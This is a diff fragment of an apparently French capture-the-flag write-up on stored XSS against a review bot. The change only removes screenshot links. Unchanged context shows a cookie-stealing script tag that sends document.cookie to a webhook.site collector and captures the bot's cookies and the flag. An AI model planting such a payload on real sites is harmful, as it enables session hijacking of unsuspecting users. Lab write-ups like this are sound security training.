@@ -13,17 +13,12 @@ utilisateur, ce qui exécute du JavaScript arbitraire dans *sa* session.
    bot for review, usually within a minute. »* → un client automatisé
    privilégié va rendre notre contenu.
 
-   ![avis du bot](Resources/sxss1.png)
-   ![nouveau commentaire](Resources/sxss2.png)
-
 2. Nous plantons un script voleur de cookies. Il se déclenche dans le contexte
    du **bot** :
 
    ```html
    <script>fetch('https://webhook.site/<id>?c='+encodeURIComponent(document.cookie))</script>
    ```
-
-   ![payload stocké](Resources/sxss4.png)
 
 3. Le bot le rend et notre collecteur reçoit ses cookies — et le flag.
 
